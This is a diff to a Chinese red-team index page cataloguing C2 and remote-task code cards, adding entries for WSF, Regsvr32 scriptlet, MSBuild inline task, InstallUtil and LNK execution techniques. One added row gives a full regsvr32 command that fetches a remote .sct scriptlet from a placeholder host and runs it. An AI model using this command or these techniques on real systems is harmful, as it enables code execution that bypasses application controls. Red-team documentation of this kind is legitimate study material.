@@ -1,8 +1,8 @@
 # 控制通道与远程任务代码卡
 
-本页是「网络流量 / 控制通道与远程任务」的代码卡目录与导航，覆盖 [RED-C2X-HANDOFF.md](../../../../RED-C2X-HANDOFF.md) 第一节与第五至九节：R-C2X-01–13、52–175，共 137 张卡，分布在 `beacon/`、`sliver/`、`caldera/`、`channel/`、`redirector/`、`profile/`、`transport/`、`framework/`、`server/`、`重定向器/`、`隧道/`、`代理链/`、`cloud/`、`implant/`。规划中的卡文件按下方各节计划路径落盘；编号只用于认领与交接，不写进文件名。
+本页是「网络流量 / 控制通道与远程任务」的代码卡目录与导航，覆盖 [RED-C2X-HANDOFF.md](../../../../RED-C2X-HANDOFF.md) 第一节与第五至九节：R-C2X-01–13、52–180，共 142 张卡，分布在 `beacon/`、`sliver/`、`caldera/`、`channel/`、`redirector/`、`profile/`、`transport/`、`framework/`、`server/`、`重定向器/`、`隧道/`、`代理链/`、`cloud/`、`implant/`。规划中的卡文件按下方各节计划路径落盘；编号只用于认领与交接，不写进文件名。
 
-当前交付状态：已交付 137 张（R-C2X-01–13、52–175，表中路径为相对链接、状态为「已交付」），其余 0 张待交付。新卡交付时按「维护约定」将计划路径改为相对链接。
+当前交付状态：已交付 142 张（R-C2X-01–13、52–180，表中路径为相对链接、状态为「已交付」），其余 0 张待交付。新卡交付时按「维护约定」将计划路径改为相对链接。
 
 相邻代码卡根目录：[免杀与终端规避代码卡](../../../检测响应/免杀与终端规避/代码卡/README.md)、[Windows 端点攻防代码卡](../../../Windows/Windows端点攻防/代码卡/README.md)；相邻主题入口：[Windows 端点攻防](../../../Windows/Windows端点攻防/README.md)。
 
@@ -285,6 +285,11 @@
 | R-C2X-173 | PowerShell 约束语言模式（CLM）状态探测脚本<br>[scripts/约束语言模式探测.md](scripts/约束语言模式探测.md) | 读取 $ExecutionContext.SessionState.LanguageMode（FullLanguage/ConstrainedL… | 见卡内前提 | 已交付 |
 | R-C2X-174 | VBScript/JScript 脚本宿主加载<br>[scripts/脚本宿主COM加载.md](scripts/脚本宿主COM加载.md) | 宿主 cscript.exe //nologo //B <SCRIPT_FILE> 或 wscript.exe //B <SCRIPT_FILE… | 见卡内前提 | 已交付 |
 | R-C2X-175 | HTA 应用启动链<br>[scripts/HTA应用启动链.md](scripts/HTA应用启动链.md) | 模板：<html><head><HTA:APPLICATION ID="app" APPLICATIONNAME="<APP_NAME>" SH… | 见卡内前提 | 已交付 |
+| R-C2X-176 | WSF/JScript XML 脚本<br>[scripts/WSF脚本参数与COM.md](scripts/WSF脚本参数与COM.md) | .wsf 结构：<?xml version="1.0"?><package><job id="<JOB_ID>"><script languag… | 见卡内前提 | 已交付 |
+| R-C2X-177 | Regsvr32 scriptlet 启动链与 LOLBIN 对照<br>[scripts/Regsvr32Scriptlet与LOLBIN对照.md](scripts/Regsvr32Scriptlet与LOLBIN对照.md) | 远程：regsvr32.exe /s /n /u /i:"http://<HOST>/<FILE>.sct" scrobj.dll | 见卡内前提 | 已交付 |
+| R-C2X-178 | MSBuild 内联任务执行配置<br>[dotnet/MSBuild内联任务.md](dotnet/MSBuild内联任务.md) | .proj 模板：<Project ToolsVersion="4.0" xmlns="http://schemas.microsoft.com… | 见卡内前提 | 已交付 |
+| R-C2X-179 | InstallUtil 安装器类执行链<br>[dotnet/InstallUtil安装器类.md](dotnet/InstallUtil安装器类.md) | C#：[System.ComponentModel.RunInstaller(true)] public class <CLASS_NAME>… | 见卡内前提 | 已交付 |
+| R-C2X-180 | LNK 快捷方式生成器<br>[scripts/LNK快捷方式生成.md](scripts/LNK快捷方式生成.md) | PowerShell：$ws = New-Object -ComObject WScript.Shell → $l = $ws.CreateSh… | 见卡内前提 | 已交付 |
 
 ## 维护约定
 
